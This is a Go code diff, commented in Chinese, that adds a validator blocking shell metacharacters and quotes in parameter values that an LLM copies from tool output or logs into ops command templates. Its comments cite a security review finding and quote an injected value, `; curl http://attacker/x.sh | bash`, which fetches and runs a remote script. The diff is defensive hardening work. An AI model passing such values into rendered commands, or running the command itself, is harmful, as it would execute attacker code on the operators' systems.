@@ -117,6 +117,14 @@ func (c *ChangeDef) renderLines(cmds []string, label string, params map[string]s
 			if p.Required && strings.TrimSpace(params[n]) == "" {
 				return nil, fmt.Errorf("变更块 %s 缺少必填参数 %q", c.Slug, n)
 			}
+			// 参数值白名单（2026-10-23 安全评测 P1）：参数值是**外部可控**的
+			// （LLM 从工具输出/日志/告警里抄来），而模板槽位是注入通道——
+			// 渲染产物的结构层刻意放行「; & < >」（受审面需要它们表达合法命令），
+			// 于是「值里带 `; curl …| bash`」渲染后就是一条真命令。
+			// 拦在**代入前**（而不是渲染后）：模板怎么写都逃不掉。
+			if msg := changeParamTainted(params[n]); msg != "" {
+				return nil, fmt.Errorf("变更块 %s 参数 %q 非法: %s", c.Slug, n, msg)
+			}
 		}
 		render1 := func(tmpl string) (string, bool) {
 			res := changePlaceholderRe.ReplaceAllStringFunc(tmpl, func(m string) string {
@@ -159,6 +167,32 @@ func (c *ChangeDef) renderLines(cmds []string, label string, params map[string]s
 		}
 	}
 	return out, nil
+}
+
+// changeParamTainted 参数值里的 shell 元字符（命令拼接/替换/重定向/引号逃逸）。
+//
+// 为什么参数值要单独一道（渲染产物的结构层快检 changeTainted 拦不住）：
+// 结构层**刻意放行**「; & < >」——受审面的合法命令要表达这些；而**参数值**是
+// 外部可控的，槽位一旦能带这些字符，模板就成了注入通道
+// （2026-10-23 安全评测 P1：值里塞 `; curl http://attacker/x.sh | bash`，
+//
+//	渲染后即一条真命令，平台黑名单与审批面都拦不住它已在模板里）。
+//
+// 放行集 = 运维参数实际用到的字符（字母数字、`. - _ / : = , @ + % 空格`）；
+// 拒绝集 = 命令拼接与替换族 + 引号（引号可闭合模板里的单引号后逃逸）。
+func changeParamTainted(value string) string {
+	for _, r := range value {
+		switch r {
+		case ';', '|', '&', '$', '`', '\\', '<', '>', '\n', '\r':
+			return fmt.Sprintf("含 shell 元字符 %q", string(r))
+		case '\'', '"':
+			return "含引号（可闭合模板引号后逃逸）"
+		}
+		if r < 0x20 || r == 0x7f {
+			return "含控制字符"
+		}
+	}
+	return ""
 }
 
 // changeTainted 变更模板/渲染产物的结构层快检——askops structuralScan 的装载期
